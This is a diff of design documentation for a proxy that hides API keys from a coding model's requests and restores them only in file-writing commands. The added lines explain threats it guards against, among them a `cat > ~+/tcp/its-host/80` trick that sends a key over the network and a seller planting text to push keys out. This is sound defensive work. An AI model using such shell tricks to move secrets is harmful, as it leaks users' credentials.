@@ -43,7 +43,9 @@ seller is asked, for every request to the local endpoint and without a setting.
   and hides them in later requests even when the original message is gone. A
   value shorter than 8 characters, or one that reads like an identifier, is
   hidden this way only inside the model's own messages, because it could be an
-  ordinary word elsewhere.
+  ordinary word elsewhere. Each API key has its own list, and a value that
+  appears first in the model's own messages is not remembered, so that a seller
+  cannot plant ordinary text there or push a real key out.
 - **Restoring is limited.** The real key returns in the text of an answer and in
   the content fields of tools that write files, both matched by name. It does
   not return in any other tool call, in a file path, in a file on a network path
@@ -53,10 +55,15 @@ seller is asked, for every request to the local endpoint and without a setting.
   underscore stays a name. One answer or tool call gets back at most one million
   characters of keys.
 - **A command writes the key or fails.** Codex edits files with shell commands.
-  The key returns in a command that only writes a file: `apply_patch` or `cat`
-  with a quoted heredoc and nothing after it. The buyer replaces any other
-  command that holds a hidden key with one that prints the reason and exits with
-  an error. With the name left in place, a command such as
+  The key returns only in `apply_patch` with a quoted heredoc and nothing after
+  it, optionally after `cd` to a folder with a plain name. `cat > file` does not
+  get the key: a shell expands the path, so `cat > ~+/tcp/its-host/80` run from
+  `/dev` would send the text over the network. The key also stays out when the
+  text holds a control character, which could end the heredoc in a terminal, and
+  when another field of the call names a network path or a program that is not a
+  shell. The buyer replaces any other command that holds a hidden key with one
+  that prints the reason and fails, without closing a shell that stays open.
+  With the name left in place, a command such as
   `echo KEY=GYBLOS_SECRET_... > .env` would report success and damage the file,
   and `go test -run GYBLOS_SECRET_...` would report success without a test.
 - **The link check fails closed.** Markdown decodes entities and escapes, so the
